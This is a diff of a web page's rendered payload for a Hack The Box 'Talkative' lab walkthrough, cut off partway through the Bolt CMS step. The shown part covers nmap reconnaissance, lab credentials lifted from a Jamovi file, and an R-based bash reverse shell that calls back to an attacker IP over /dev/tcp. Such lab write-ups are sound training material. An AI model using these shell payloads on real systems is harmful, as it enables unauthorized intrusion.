@@ -1,11 +1,11 @@
 2:"$Sreact.fragment"
 3:I[7121,[],""]
 4:I[4581,[],""]
-b:"static/chunks/500-fc3b64d9ff4a32a7.js"
-c:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
-d:I[8500,["500","$b","851","$c"],""]
+b:"static/chunks/756-2961afd2408d2d90.js"
+c:"static/chunks/app/writing/%5Bslug%5D/page-2e96565c57eeecec.js"
+d:I[1704,["756","$b","851","$c"],"SiteLink"]
 e:"MobileNavigation"
-f:I[7549,["500","$b","851","$c"],"$e"]
+f:I[7549,["756","$b","851","$c"],"$e"]
 1a:"ViewportBoundary"
 1b:I[484,[],"$1a"]
 1c:"MetadataBoundary"
@@ -14,20 +14,21 @@ f:I[7549,["500","$b","851","$c"],"$e"]
 6:X
 6:C
 7:X
-a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","/research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","prefetch":false,"children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Talkative Walkthrough"}],["$","p",null,{"className":"article-dek","children":"Unauthenticated Jamovi R execution exposed Bolt credentials, Bolt code execution and password reuse reached Saul on the host, then an unauthenticated MongoDB takeover enabled a Rocket.Chat webhook shell whose dangerous capability read the host's root flag."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Talkative"}],["$","small",null,{"children":"Linux · Hard"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T11:10:29.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
+a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","children":"Projects"}],["$","$Ld","/research",{"href":"/research","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Talkative Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"Unauthenticated Jamovi R execution exposed Bolt credentials, Bolt code execution and password reuse reached Saul on the host, then an unauthenticated MongoDB takeover enabled a Rocket.Chat webhook shell whose dangerous capability read the host's root flag."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Talkative"}],["$","small",null,{"children":["Linux"," · ","Hard"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T11:10:29.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
 8:[["children",{"s":{"n":"slug","t":"d","k":"hackthebox-talkative-walkthrough","s":[]},"h":65632,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@9","v":"$6","s":"$7"},"c":"$Qa"}]]
 1:[["children",{"s":"writing","h":131136,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@5","v":"$6","s":"$7"},"c":"$Q8"}]]
-0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Talkative Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Chat webhook shell whose dangerous capability read the host's root flag."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"index, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-talkative-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Talkative Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Chat webhook shell whose dangerous capability read the host's root flag."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-talkative-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-talkative-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-talkative-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Talkative Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T11:10:29.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T11:10:29.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Talkative Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Chat webhook shell whose dangerous capability read the host's root flag."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-talkative-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Talkative Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}],["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}],["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}],["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}],"$L1f","$L20"]}]}],null]}],null]}],"p":"$@21","v":null,"s":"$7"}},"a":"$@22","u":"$@23","b":"ddC_RcSmY2laJBHPkFOkc"}
-24:"ArticleReadingGuide"
-25:I[8945,["500","$b","851","$c"],"$24"]
-28:I[484,[],"OutletBoundary"]
-2a:I[6869,[],"IconMark"]
+0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Talkative Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Unauthenticated Jamovi R execution exposed Bolt credentials, Bolt code execution and password reuse reached Saul on the host..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"index, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-talkative-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Talkative Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Unauthenticated Jamovi R execution exposed Bolt credentials, Bolt code execution and password reuse reached Saul on the host..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-talkative-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-talkative-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-talkative-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Talkative Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T11:10:29.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T11:10:29.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Talkative Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Unauthenticated Jamovi R execution exposed Bolt credentials, Bolt code execution and password reuse reached Saul on the host..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-talkative-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Talkative Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"16x16 32x32 48x48"}],"$L1f","$L20","$L21","$L22","$L23"]}]}],null]}],null]}],"p":"$@24","v":null,"s":"$7"}},"a":"$@25","u":"$@26","b":"NKzrcSzNK4fmrwwktyfg-"}
+27:I[1869,["756","$b","851","$c"],"Optional"]
+28:"ArticleReadingGuide"
+29:I[8725,["756","$b","851","$c"],"$28"]
+2c:I[484,[],"OutletBoundary"]
+2e:I[6869,[],"IconMark"]
 :HL["/writing/covers/hackthebox-talkative-walkthrough.webp","image",{"fetchPriority":"high"}]
-:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
+:HL["/_next/static/css/096f4e30bf4f349c.css","style"]
 10:["$","a",null,{"href":"https://www.hackthebox.com/machines/talkative","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]
 11:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-talkative-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Talkative machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Talkative machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/talkative","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
 12:["$","div",null,{"className":"article-rule"}]
-26:T9936,<p><strong>Attacker IP:</strong> 10.10.16.84<br><strong>Target IP:</strong> 10.129.227.113<br><strong>Difficulty:</strong> Hard<br><strong>OS:</strong> Linux (Ubuntu 20.04 host + multiple Docker containers)  </p>
+2a:Ta943,<p><strong>Attacker IP:</strong> 10.10.16.84<br><strong>Target IP:</strong> 10.129.227.113<br><strong>Difficulty:</strong> Hard<br><strong>OS:</strong> Linux (Ubuntu 20.04 host + multiple Docker containers)  </p>
 <hr>
 
 
@@ -44,7 +45,7 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <hr>
 <h2 id="step-1-reconnaissance-nmap">Step 1: Reconnaissance: Nmap</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 1"><code class="language-bash" data-language="bash"># First, add the target to /etc/hosts so we can use the hostname
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 1"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># First, add the target to /etc/hosts so we can use the hostname
 echo "10.129.227.113 talkative.htb" | sudo tee -a /etc/hosts
 
 # Full port scan with service/version detection and default scripts
@@ -59,7 +60,7 @@ nmap -p 22,80,3000,8080,8081,8082 -sCV 10.129.227.113
 </ul>
 <p>Adding the hostname to <code>/etc/hosts</code> is important because the web server redirects to <code>talkative.htb</code> by hostname. Without this, our browser can't resolve it.</p>
 <h3 id="results">Results</h3>
-<pre tabindex="0" aria-label="Code or terminal block 2"><code>22/tcp   filtered  ssh
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 2"><span class="article-code-toolbar" data-language="text"></span><code>22/tcp   filtered  ssh
 80/tcp   open      Apache httpd 2.4.52 (Bolt CMS)
 3000/tcp open      Rocket.Chat (Meteor framework)
 8080/tcp open      Tornado httpd 5.0 (Jamovi)
@@ -68,10 +69,10 @@ nmap -p 22,80,3000,8080,8081,8082 -sCV 10.129.227.113
 </code></pre>
 
 <ul>
-<li><strong>Port 22 is filtered</strong> : SSH is blocked from the outside. This tells us we can't brute-force SSH externally. We'll need to find a way in through the web services first.</li>
-<li><strong>Three separate web services</strong> : port 80, 3000, and 8080 each run completely different applications. Each is a potential attack vector.</li>
-<li><strong>8081/8082 returning 404</strong> : these are likely related to Jamovi (same Tornado framework). Not immediately useful, but noted.</li>
-<li><strong>Apache/2.4.52 on Debian</strong> : the Apache version leaks the underlying OS, helping us narrow down exploit compatibility later.</li>
+<li><strong>Port 22 is filtered</strong>: SSH is blocked from the outside. This tells us we can't brute-force SSH externally. We'll need to find a way in through the web services first.</li>
+<li><strong>Three separate web services</strong>: port 80, 3000, and 8080 each run completely different applications. Each is a potential attack vector.</li>
+<li><strong>8081/8082 returning 404</strong>: these are likely related to Jamovi (same Tornado framework). Not immediately useful, but noted.</li>
+<li><strong>Apache/2.4.52 on Debian</strong>: the Apache version leaks the underlying OS, helping us narrow down exploit compatibility later.</li>
 </ul>
 <hr>
 <h2 id="step-2-web-enumeration">Step 2: Web Enumeration</h2>
@@ -97,59 +98,59 @@ nmap -p 22,80,3000,8080,8081,8082 -sCV 10.129.227.113
 <li><strong>Employee names = potential usernames.</strong> These three email addresses will be credential candidates everywhere.</li>
 <li><strong>Product mentions = attack surface hints.</strong> The website literally tells us which software is running. Jamovi on port 8080 and Rocket.Chat on port 3000 are confirmed attack vectors.</li>
 <li><strong>No-auth services are gold.</strong> Jamovi needs no login. That's our lowest-resistance entry point - try it first.</li>
-<li><strong>CMS admin panels are high-value targets.</strong> Bolt's <code>/bolt</code> login page means if we get credentials, we may get code execution through template/plugin functionality.</li>
+<li><strong>CMS admin panels are high-value targets.</strong> Bolt's <code class="article-code-short">/bolt</code> login page means if we get credentials, we may get code execution through template/plugin functionality.</li>
 </ul>
 <hr>
 <h2 id="step-3-jamovi-rce-shell-in-container-1">Step 3: Jamovi RCE: Shell in Container 1</h2>
 <h3 id="background">Background</h3>
-<p>Jamovi is a statistical analysis application that includes an <strong>Rj Editor</strong> - a built-in R language interpreter. R has a <code>system()</code> function that executes OS commands. Since Jamovi runs as root inside a Docker container and has no authentication, we can execute arbitrary OS commands with zero effort.</p>
+<p>Jamovi is a statistical analysis application that includes an <strong>Rj Editor</strong> - a built-in R language interpreter. R has a <code class="article-code-short">system()</code> function that executes OS commands. Since Jamovi runs as root inside a Docker container and has no authentication, we can execute arbitrary OS commands with zero effort.</p>
 
 <p><strong>Start a listener on Kali:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 3"><code class="language-bash" data-language="bash">nc -lnvp 443
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 3"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nc -lnvp 443
 </code></pre>
-<p><strong>In Jamovi (<span class="article-lab-address">http://talkative.htb:8080<span> (lab-only address)</span></span>):</strong></p>
+<p><strong>In Jamovi (<span class="article-lab-address">http://talkative.htb:8080</span>):</strong></p>
 <ol>
 <li>Click the <strong>Analyses</strong> tab</li>
 <li>Click the <strong>R</strong> button → select <strong>Rj Editor</strong></li>
 <li>Paste the reverse shell payload:</li>
 </ol>
-<pre tabindex="0" aria-label="r code or terminal block 4"><code class="language-r" data-language="r">system("bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.16.84/443 0&gt;&amp;1'", intern=TRUE)
+<pre data-code-bar role="group" tabindex="0" aria-label="r code, block 4"><span class="article-code-toolbar" data-language="r"></span><code class="language-r" data-language="r">system("bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.16.84/443 0&gt;&amp;1'", intern=TRUE)
 </code></pre>
 <ol>
 <li>Press <strong>Ctrl+Shift+Enter</strong> to execute</li>
 </ol>
 
-<p>R's <code>system()</code> function passes commands directly to the OS shell. The <code>intern=TRUE</code> parameter captures stdout. We use bash's <code>/dev/tcp</code> pseudo-device to create a TCP connection back to our machine, redirecting stdin/stdout/stderr through it - giving us an interactive shell.</p>
+<p>R's <code class="article-code-short">system()</code> function passes commands directly to the OS shell. The <code>intern=TRUE</code> parameter captures stdout. We use bash's <code class="article-code-short">/dev/tcp</code> pseudo-device to create a TCP connection back to our machine, redirecting stdin/stdout/stderr through it - giving us an interactive shell.</p>
 
-<pre tabindex="0" aria-label="Code or terminal block 5"><code>root@b06821bbda78:/# id
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 5"><span class="article-code-toolbar" data-language="text"></span><code>root@b06821bbda78:/# id
 uid=0(root) gid=0(root) groups=0(root)
 </code></pre>
 <p>We are <strong>root inside a Docker container</strong>. The hostname (<code>b06821bbda78</code>) is a container ID, confirming we're not on the real host yet.</p>
 
 <ul>
 <li><strong>Trust the software's own features.</strong> We didn't exploit a memory corruption bug - we used the application exactly as designed. The built-in R interpreter IS the vulnerability because it was exposed without authentication.</li>
-<li><strong>Run as root in containers.</strong> Docker containers often run processes as root internally. This is bad practice but common. Root inside the container means we can do anything within it - including reading sensitive files.</li>
+<li><strong>Root is common inside containers.</strong> Docker containers often run processes as root internally. This is bad practice but common. Root inside the container means we can do anything within it - including reading sensitive files.</li>
 <li><strong>Reverse shells, not bind shells.</strong> We connect back to ourselves (reverse) rather than opening a port on the target (bind), because firewalls typically block inbound connections but allow outbound ones.</li>
 </ul>
 <hr>
 <h2 id="step-4-credential-extraction-from-omv-file">Step 4: Credential Extraction from .omv File</h2>
 <h3 id="what-we-find">What we find</h3>
-<p>In <code>/root</code> of the Jamovi container:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 6"><code class="language-bash" data-language="bash">ls /root
+<p>In <code class="article-code-short">/root</code> of the Jamovi container:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 6"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ls /root
 # bolt-administration.omv
 </code></pre>
-<p>A <code>.omv</code> file is a Jamovi project document. The name "bolt-administration" is an obvious hint.</p>
+<p>A <code class="article-code-short">.omv</code> file is a Jamovi project document. The name "bolt-administration" is an obvious hint.</p>
 
 <p><strong>In the container - base64 encode the file:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 7"><code class="language-bash" data-language="bash">cat /root/bolt-administration.omv | base64 -w 0
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 7"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /root/bolt-administration.omv | base64 -w 0
 </code></pre>
 <p><strong>On Kali - decode and extract:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 8"><code class="language-bash" data-language="bash">echo 'BASE64_STRING' | base64 -d &gt; /tmp/bolt-administration.omv
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 8"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">echo 'BASE64_STRING' | base64 -d &gt; /tmp/bolt-administration.omv
 cd /tmp &amp;&amp; unzip bolt-administration.omv
 cat xdata.json | python3 -m json.tool
 </code></pre>
 
-<p><code>.omv</code> files are just ZIP archives. Inside, <code>xdata.json</code> contains the spreadsheet data. Someone stored credentials in a Jamovi spreadsheet and left it on the server - a classic example of insecure credential storage.</p>
+<p><code class="article-code-short">.omv</code> files are just ZIP archives. Inside, <code>xdata.json</code> contains the spreadsheet data. Someone stored credentials in a Jamovi spreadsheet and left it on the server - a classic example of insecure credential storage.</p>
 <h3 id="credentials-found">Credentials found</h3>
 <table tabindex="0" aria-label="Credentials found data table">
 <thead>
@@ -160,15 +161,15 @@ cat xdata.json | python3 -m json.tool
 </thead>
 <tbody><tr>
 <td><code>matt@talkative.htb</code></td>
-<td><code>jeO09ufhWD&lt;s</code></td>
+<td><code class="article-code-short">jeO09ufhWD&lt;s</code></td>
 </tr>
 <tr>
 <td><code>janit@talkative.htb</code></td>
-<td><code>bZ89h}V&lt;S_DA</code></td>
+<td><code class="article-code-short">bZ89h}V&lt;S_DA</code></td>
 </tr>
 <tr>
 <td><code>saul@talkative.htb</code></td>
-<td><code>)SQWGm&gt;9KHEA</code></td>
+<td><code class="article-code-short">)SQWGm&gt;9KHEA</code></td>
 </tr>
 </tbody></table>
 
@@ -184,39 +185,39 @@ cat xdata.json | python3 -m json.tool
 <p>Bolt CMS is a PHP-based content management system. When logged in as admin, it allows editing PHP configuration files and Twig templates. We'll abuse the ability to edit <code>bundles.php</code> - a PHP file that's executed when Bolt loads - to inject a reverse shell.</p>
 
 <p><strong>Navigate to Bolt admin:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 9"><code>http://talkative.htb/bolt/login
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 9"><span class="article-code-toolbar" data-language="text"></span><code>http://talkative.htb/bolt/login
 Username: admin
 Password: REDACTED   (matt's password - reused by the admin account)
 </code></pre>
 <p><strong>Start a listener:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 10"><code class="language-bash" data-language="bash">nc -lnvp 443
